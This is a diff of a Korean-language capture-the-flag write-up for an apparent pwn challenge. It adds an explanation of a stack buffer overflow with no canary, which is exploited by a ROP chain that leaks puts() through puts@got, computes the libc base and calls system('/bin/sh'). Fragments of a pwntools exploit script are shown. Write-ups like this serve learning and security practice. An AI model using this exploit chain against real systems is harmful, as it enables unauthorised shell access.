@@ -10,10 +10,12 @@ updated: 2026-12-07
 # Structure
 ![main()](6f07d449f8.png)
 0x40 크기의 버퍼를 생성하고, 0x400 크기의 입력 값을 read() 함수로 입력받은 후에 버퍼 사이즈만큼 버퍼에 들어있는 값을 출력하는 함수이다.
-<empty-block/>
-<empty-block/>
-<empty-block/>
+![checksec](1d1c4f90dd.png)
+NX를 제외한 보호 기법들이 걸려있지 않다.
 # Vuln
+0x40 크기의 버퍼에 0x400 크기의 입력 값을 받아 bof가 발생하며, 카나리가 없어 카나리 릭 없이도 원하는 return 값으로 조작할 수 있다.
+따라서 puts() 함수에 puts@got 주소를 인자로 넣어 실행시키는 ROP를 수행하면 puts() 함수의 주소를 얻을 수 있고, 얻은 주소에 puts() offset을 빼면 libc base 주소를 얻을 수 있다.
+얻은 libc base 주소로 system() 함수와 “/bin/sh” 문자열 오프셋 주소를 더하여 system(”/bin/sh”)을 호출하는 ROP를 작성해 실행시키면 쉘을 얻을 수 있다.
 # Exploit
 ```python
 from pwn import *
@@ -52,7 +54,7 @@ payload2 = buf+rbp+pop_rdi_ret+binsh_addr+ret+system
 p.sendline(payload2)
 p.interactive()
 ```
-<empty-block/>
+따라서 puts() 함수 주소를 출력하는 ROP와 libc base를 계산하여 system(”/bin/sh”)을 수행하는 코드를 실행함
 <empty-block/>
 ![](3341b089da.png)
 플래그를 얻을 수 있다.
